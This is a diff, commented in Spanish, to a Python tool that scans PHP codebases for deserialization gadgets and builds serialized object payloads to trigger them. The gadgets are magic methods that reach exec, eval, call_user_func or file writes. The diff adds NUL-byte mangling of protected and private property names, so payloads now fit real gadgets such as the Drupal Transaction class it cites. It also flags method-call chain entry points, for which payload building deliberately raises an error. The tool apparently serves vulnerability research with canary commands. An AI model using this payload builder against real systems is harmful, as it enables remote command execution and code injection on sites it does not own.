@@ -13,13 +13,49 @@ terceros que puede no estar ahi, esto busca un gadget DENTRO DEL PROPIO CODIGO d
   2) exec        : __wakeup/__destruct -> system/exec/passthru/shell_exec($this->cmd)
   3) call_func   : __wakeup/__destruct -> call_user_func($this->func[, $this->arg])
   4) eval_code   : __wakeup/__destruct -> eval($this->code)
+  5) method_call : __wakeup/__destruct -> $this->prop->metodo(...)  (CHAIN ENTRY POINT, no
+     sink en si mismo -- ver nota mas abajo)
 
-Criterio de propiedad publica (relajado respecto a la version anterior):
-  - Se acepta una propiedad declarada con "public $X" (PHP 7/8).
-  - Tambien se acepta una propiedad NO declarada con ninguna visibilidad (PHP crea propiedades
-    dinamicas publicas -- al serializar, se usa el nombre sin mangle, igual que public declarado).
-  - Se rechaza si esta declarada como "private $X" o "protected $X" (el serializado usaria
-    NUL-bytes que el payload manual no puede reproducir facilmente).
+Sobre el patron 5 (method_call) -- por que existe y por que NO produce un exploit:
+  Los 4 patrones anteriores asumen la forma mas simple de gadget: una propiedad ESCALAR de
+  $this pasada DIRECTAMENTE a una funcion peligrosa conocida (file_put_contents/exec/
+  call_user_func/eval). Pero la forma mas comun en cadenas de deserializacion PHP reales
+  (las que generan herramientas como PHPGGC para Laravel/Symfony/Monolog/Guzzle, y la que usa
+  de verdad Drupal\\Core\\Database\\Transaction::__destruct() -- confirmado leyendo el fix real de
+  SA-CORE-2025-006, que añade un __wakeup() que lanza excepcion precisamente para bloquear esta
+  cadena) es INDIRECTA: el metodo magico llama a un METODO sobre OTRA propiedad de $this que es
+  ella misma un objeto (ej. "$this->connection->popTransaction($this->name)"). Ese objeto
+  anidado es controlado por el atacante (va serializado dentro del mismo payload), asi que la
+  clase ES un punto de entrada real de una cadena POP (property-oriented programming) -- pero
+  el efecto final (escritura de fichero, exec, etc.) depende de que EXISTA una SEGUNDA clase,
+  en algun sitio del codigo (core, modulo, o vendor/) que implemente ese mismo nombre de metodo
+  de forma peligrosa. Encontrar esa segunda clase (y las que a su vez necesite) es un problema
+  de busqueda de grafo de compatibilidad de metodos a traves de TODO el codigo disponible,
+  cualitativamente distinto (y mucho mas caro) que esta heuristica de una sola clase/metodo.
+  Por eso este modulo SOLO registra method_call como hallazgo diagnostico (clase, propiedad,
+  metodo llamado) y build_payload() se niega explicitamente a fabricar un payload para el --
+  el caller debe tratarlo como "punto de entrada candidato, cadena no completada", nunca como
+  "gadget verificado".
+
+Criterio de visibilidad de propiedad (generalizado -- ya NO se descartan protected/private):
+  - public / no declarada (dinamica): se serializa con el nombre tal cual, sin mangle.
+  - protected: PHP serializa su clave como "\0*\0<nombre>" (NUL + "*" + NUL + nombre).
+  - private: PHP serializa su clave como "\0<Clase>\0<nombre>" (NUL + nombre COMPLETO de la
+    clase donde se declara, namespace incluido, + NUL + nombre). El byte-length que precede
+    cada clave serializada (s:N:"...") cuenta BYTES reales, incluyendo los NUL -- igual que
+    herramientas reales (PHPGGC) generan a mano. Confirmado necesario leyendo el gadget REAL de
+    Drupal\\Core\\Database\\Transaction::__destruct() (SA-CORE-2025-006): su propiedad relevante,
+    $connection, esta declarada "protected" -- con la version anterior de este criterio
+    (solo public/dinamica) ese gadget real habria sido descartado sin mirarlo siquiera. Esta
+    NO es una tecnica inventada para este CVE: es como unserialize() funciona para TODA clase
+    PHP con propiedades protected/private, asi que generaliza a cualquier gadget futuro con esa
+    forma, no solo a este.
+  - Caso NO soportado (heuristica, no un parser real): el nombre de la clase DECLARANTE puede
+    diferir del nombre de la clase que define el metodo magico si hay herencia -- este modulo
+    usa `full_class_name` de la clase escaneada como aproximacion; si la propiedad en realidad
+    se declara en una clase padre con otro nombre, el mangle seria incorrecto. Riesgo aceptado
+    (documentado) porque el caso comun -- propiedad declarada en la misma clase que el metodo
+    magico -- es el que de verdad aparece en gadgets reales (incluido Transaction).
 
 Alcance deliberadamente estrecho ("no false positives" es la regla del proyecto):
   - No parses PHP reales -- heuristicas regex + conteo de llaves.
@@ -32,7 +68,7 @@ from __future__ import annotations
 
 import os
 import re
-from dataclasses import dataclass
+from dataclasses import dataclass, field
 from typing import Optional
 
 _SCAN_EXT = (".php",)
@@ -45,7 +81,7 @@ class DeserializationGadget:
     class_name: str
     namespace: str              # "" si no hay namespace (PHP global)
     magic_method: str           # "__wakeup" o "__destruct"
-    gadget_type: str            # "file_write" | "exec" | "call_func" | "eval_code"
+    gadget_type: str            # "file_write" | "exec" | "call_func" | "eval_code" | "method_call"
     file: str
     line: int
     # file_write
@@ -59,6 +95,12 @@ class DeserializationGadget:
     arg_prop: str = ""          # propiedad usada como argumento (puede ser "")
     # eval_code
     code_prop: str = ""         # propiedad usada como codigo PHP a evaluar
+    # method_call (ver nota de diseño arriba -- diagnostico, NO sink fabricable)
+    obj_prop: str = ""          # propiedad-objeto sobre la que se llama el metodo
+    called_method: str = ""     # nombre del metodo llamado sobre obj_prop
+    # visibilidad de cada propiedad usada (nombre -> "public"|"protected"|"private"|"dynamic"),
+    # usada por build_payload() para generar la clave serializada con el mangle correcto
+    visibility: dict = field(default_factory=dict)
 
     @property
     def full_class_name(self) -> str:
@@ -82,7 +124,18 @@ def _find_matching_brace(text: str, open_pos: int) -> int:
     return n
 
 
-_CLASS_RE = re.compile(r"\bclass\s+(\w+)\b[^{]*\{")
+# Anclado a (opcionalmente indentado) inicio de linea, con modificadores PHP comunes
+# opcionales -- NO "\bclass\s+(\w+)" suelto, que matcheaba de verdad dentro de comentarios/
+# docblocks con frases como "A wrapper class for ..." o "This class acts as ...", capturando
+# "for"/"acts" como class_name y arruinando full_class_name (bug real encontrado en vivo
+# escaneando el Drupal\Core\Database\Transaction.php REAL -- su docblock dice literalmente
+# "A wrapper class for creating and managing database transactions", que la version anterior
+# de este regex matcheaba ANTES de la declaracion real de la clase en la linea siguiente).
+# Una linea de comentario normal (docblock o //) nunca empieza directamente por "class" tras
+# su indentacion -- empieza por "*", "/*", "//", etc. -- asi que anclar al inicio de linea
+# evita el falso-positivo sin necesitar un parser PHP real.
+_CLASS_RE = re.compile(
+    r"^[ \t]*(?:abstract\s+|final\s+|readonly\s+)*class\s+(\w+)\b[^{]*\{", re.M)
 _NAMESPACE_RE = re.compile(r"^\s*namespace\s+([\w\\]+)\s*;", re.M)
 _MAGIC_METHOD_RE = re.compile(r"\bfunction\s+(__wakeup|__destruct)\s*\([^)]*\)\s*\{")
 
@@ -101,25 +154,39 @@ _CALL_USER_FUNC_RE = re.compile(
 # patron 4: eval($this->code)  [incluyendo eval($this->X . <algo>)]
 _EVAL_RE = re.compile(r"\beval\s*\(\s*\$this->(\w+)")
 
+# patron 5: $this->prop->metodo(...)  -- llamada a un metodo sobre una propiedad-objeto.
+# Punto de entrada de cadena POP (property-oriented programming), NO un sink en si mismo --
+# ver nota de diseño en el docstring del modulo sobre por que build_payload() rechaza este tipo.
+_METHOD_CALL_RE = re.compile(r"\$this->(\w+)->(\w+)\s*\(")
+
+
+def _prop_visibility(class_body: str, prop: str) -> str:
+    """Visibilidad declarada de `prop` dentro de `class_body`: "public", "protected",
+    "private", o "dynamic" (no declarada -- PHP crea una propiedad dinamica publica).
+
+    Heuristica (no un parser real): primera declaracion que matchee gana. No resuelve
+    herencia -- si `prop` en realidad la declara una clase padre con otra visibilidad, esto
+    la trata como dinamica/publica (ver nota de alcance en el docstring del modulo)."""
+    if re.search(rf"\bprivate\s+(?:\??[\w|]+\s+)?\${re.escape(prop)}\b", class_body):
+        return "private"
+    if re.search(rf"\bprotected\s+(?:\??[\w|]+\s+)?\${re.escape(prop)}\b", class_body):
+        return "protected"
+    if re.search(rf"\bpublic\s+(?:\??[\w|]+\s+)?\${re.escape(prop)}\b", class_body):
+        return "public"
+    return "dynamic"  # no declarada = propiedad dinamica publica en PHP
+
 
 def _prop_is_serializable_public(class_body: str, prop: str) -> bool:
-    """True si la propiedad `prop` se puede serializar como public (sin mangle NUL).
-
-    Acepta: (a) declarada explicitamente como public, (b) no declarada con ninguna
-    visibilidad (propiedad dinamica PHP -- se serializa igual que public).
-    Rechaza: declarada private o protected (requeriria NUL-bytes en el payload).
-    """
-    if re.search(rf"\bpublic\s+(?:\??[\w|]+\s+)?\${re.escape(prop)}\b", class_body):
-        return True
-    if re.search(rf"\b(?:private|protected)\s+(?:\??[\w|]+\s+)?\${re.escape(prop)}\b",
-                 class_body):
-        return False  # visibility restringida -- mangle NUL necesario
-    return True  # no declarada = propiedad dinamica publica en PHP
+    """Compatibilidad hacia atras -- ver _prop_visibility(). Devuelve True para CUALQUIER
+    visibilidad: desde que build_payload() sabe generar la clave serializada con el mangle
+    NUL-byte correcto para protected/private (ver nota de diseño del modulo), esta funcion ya
+    no rechaza nada; se mantiene solo porque algun caller antiguo podria seguir importandola."""
+    return True
 
 
 def find_file_write_gadget(root: str) -> Optional[DeserializationGadget]:
     """Compatibilidad hacia atras: devuelve el primer gadget de cualquier tipo que
-    find_all_gadgets encuentre, priorizando file_write > exec > call_func > eval."""
+    find_all_gadgets encuentre, priorizando file_write > exec > call_func > eval > method_call."""
     gadgets = find_all_gadgets(root, limit=1)
     return gadgets[0] if gadgets else None
 
@@ -178,54 +245,69 @@ def find_all_gadgets(root: str, limit: int = 10) -> list[DeserializationGadget]:
                 fm = _FILE_PUT_CONTENTS_RE.search(method_body)
                 if fm:
                     p_prop, c_prop = fm.group(1), fm.group(2)
-                    if (_prop_is_serializable_public(class_body, p_prop)
-                            and _prop_is_serializable_public(class_body, c_prop)):
-                        results.append(DeserializationGadget(
-                            class_name=cname, namespace=namespace, magic_method=magic,
-                            gadget_type="file_write", file=rel, line=line,
-                            path_prop=p_prop, content_prop=c_prop))
-                        if len(results) >= limit:
-                            return results
-                        continue  # no seguir buscando otros patrones en este mismo metodo
+                    results.append(DeserializationGadget(
+                        class_name=cname, namespace=namespace, magic_method=magic,
+                        gadget_type="file_write", file=rel, line=line,
+                        path_prop=p_prop, content_prop=c_prop,
+                        visibility={p_prop: _prop_visibility(class_body, p_prop),
+                                    c_prop: _prop_visibility(class_body, c_prop)}))
+                    if len(results) >= limit:
+                        return results
+                    continue  # no seguir buscando otros patrones en este mismo metodo
 
                 # --- patron 2: exec ---
                 em = _EXEC_CALL_RE.search(method_body)
                 if em:
                     exec_fn, cmd_p = em.group(1), em.group(2)
-                    if _prop_is_serializable_public(class_body, cmd_p):
-                        results.append(DeserializationGadget(
-                            class_name=cname, namespace=namespace, magic_method=magic,
-                            gadget_type="exec", file=rel, line=line,
-                            cmd_prop=cmd_p, exec_func=exec_fn))
-                        if len(results) >= limit:
-                            return results
-                        continue
+                    results.append(DeserializationGadget(
+                        class_name=cname, namespace=namespace, magic_method=magic,
+                        gadget_type="exec", file=rel, line=line,
+                        cmd_prop=cmd_p, exec_func=exec_fn,
+                        visibility={cmd_p: _prop_visibility(class_body, cmd_p)}))
+                    if len(results) >= limit:
+                        return results
+                    continue
 
                 # --- patron 3: call_user_func ---
                 cf = _CALL_USER_FUNC_RE.search(method_body)
                 if cf:
                     func_p = cf.group(1)
                     arg_p = cf.group(2) or ""
-                    if _prop_is_serializable_public(class_body, func_p):
-                        results.append(DeserializationGadget(
-                            class_name=cname, namespace=namespace, magic_method=magic,
-                            gadget_type="call_func", file=rel, line=line,
-                            func_prop=func_p, arg_prop=arg_p))
-                        if len(results) >= limit:
-                            return results
-                        continue
+                    vis = {func_p: _prop_visibility(class_body, func_p)}
+                    if arg_p:
+                        vis[arg_p] = _prop_visibility(class_body, arg_p)
+                    results.append(DeserializationGadget(
+                        class_name=cname, namespace=namespace, magic_method=magic,
+                        gadget_type="call_func", file=rel, line=line,
+                        func_prop=func_p, arg_prop=arg_p, visibility=vis))
+                    if len(results) >= limit:
+                        return results
+                    continue
 
                 # --- patron 4: eval ---
                 ev = _EVAL_RE.search(method_body)
                 if ev:
                     code_p = ev.group(1)
-                    if _prop_is_serializable_public(class_body, code_p):
-                        results.append(DeserializationGadget(
-                            class_name=cname, namespace=namespace, magic_method=magic,
-                            gadget_type="eval_code", file=rel, line=line,
-                            code_prop=code_p))
-                        if len(results) >= limit:
-                            return results
+                    results.append(DeserializationGadget(
+                        class_name=cname, namespace=namespace, magic_method=magic,
+                        gadget_type="eval_code", file=rel, line=line,
+                        code_prop=code_p,
+                        visibility={code_p: _prop_visibility(class_body, code_p)}))
+                    if len(results) >= limit:
+                        return results
+                    continue
+
+                # --- patron 5: method_call (chain entry point, diagnostico -- ver docstring) ---
+                mc = _METHOD_CALL_RE.search(method_body)
+                if mc:
+                    obj_p, called_m = mc.group(1), mc.group(2)
+                    results.append(DeserializationGadget(
+                        class_name=cname, namespace=namespace, magic_method=magic,
+                        gadget_type="method_call", file=rel, line=line,
+                        obj_prop=obj_p, called_method=called_m,
+                        visibility={obj_p: _prop_visibility(class_body, obj_p)}))
+                    if len(results) >= limit:
+                        return results
 
     return results
 
@@ -248,8 +330,25 @@ def build_payload(gadget: DeserializationGadget, *,
     - exec        : requiere cmd  (p.ej. "touch /tmp/canary.txt")
     - call_func   : requiere cmd  (se manda como callable='system', arg=cmd)
     - eval_code   : requiere php_code (p.ej. "file_put_contents('/tmp/x','y');")
+    - method_call : NUNCA soportado aqui -- ver nota de diseño en el docstring del modulo.
+      Es un punto de entrada de cadena (clase + propiedad-objeto + metodo llamado sobre ella),
+      no un sink autocontenido: fabricar "un payload" para el requeriria ADEMAS una segunda
+      clase gadget (en algun sitio del codigo) cuyo metodo `called_method` tenga un efecto
+      peligroso, y esta funcion no busca esa segunda clase. Levanta ValueError a proposito en
+      vez de fabricar un objeto que solo reconstruiria la propiedad sin ningun efecto real --
+      el caller debe reportarlo como hallazgo diagnostico (cadena no completada), nunca
+      alimentarlo a este constructor.
     """
     cls = gadget.full_class_name
+
+    if gadget.gadget_type == "method_call":
+        raise ValueError(
+            f"build_payload() no fabrica exploits para gadget_type='method_call' "
+            f"(clase {cls!r}, {gadget.magic_method} -> "
+            f"$this->{gadget.obj_prop}->{gadget.called_method}(...)): es un punto de entrada "
+            f"de cadena POP, no un sink autocontenido -- se necesitaria una segunda clase "
+            f"gadget que implemente '{gadget.called_method}' con un efecto peligroso, que esta "
+            f"funcion no busca. Trata este gadget como hallazgo diagnostico, no como exploit.")
 
     if gadget.gadget_type == "file_write":
         props = [(gadget.path_prop, file_path), (gadget.content_prop, file_content)]
@@ -276,7 +375,26 @@ def build_payload(gadget: DeserializationGadget, *,
 
     parts = [f'O:{len(cls)}:"{cls}":{len(props)}:{{']
     for name, value in props:
+        key = _mangle_prop_key(name, gadget.visibility.get(name, "public"), cls)
+        key_bytes = key.encode("utf-8")
         enc = value.encode("utf-8")
-        parts.append(f's:{len(name)}:"{name}";s:{len(enc)}:"{value}";')
+        parts.append(f's:{len(key_bytes)}:"{key}";s:{len(enc)}:"{value}";')
     parts.append("}")
     return "".join(parts)
+
+
+def _mangle_prop_key(prop: str, visibility: str, class_name: str) -> str:
+    """Genera la clave serializada REAL que PHP usa para una propiedad, segun su visibilidad
+    (ver nota "Criterio de visibilidad de propiedad" en el docstring del modulo):
+
+      - public / dynamic: el nombre tal cual, sin mangle.
+      - protected: "\\0*\\0<nombre>"           (NUL + "*" + NUL + nombre)
+      - private:   "\\0<class_name>\\0<nombre>" (NUL + nombre completo de la clase + NUL + nombre)
+
+    `class_name` debe ser la clase DONDE SE DECLARA la propiedad (aqui, la clase escaneada que
+    tiene el metodo magico -- ver limitacion de herencia documentada en el docstring)."""
+    if visibility == "protected":
+        return f"\0*\0{prop}"
+    if visibility == "private":
+        return f"\0{class_name}\0{prop}"
+    return prop
